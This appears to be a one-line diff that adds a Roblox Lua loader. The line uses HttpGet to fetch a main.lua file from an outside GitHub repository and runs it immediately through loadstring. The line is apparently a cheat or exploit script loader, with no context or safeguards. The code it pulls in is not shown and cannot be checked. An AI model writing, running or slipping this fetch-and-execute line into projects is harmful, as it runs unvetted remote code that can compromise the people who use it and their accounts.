@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/hungwokang/-heat/main/main.lua"))()
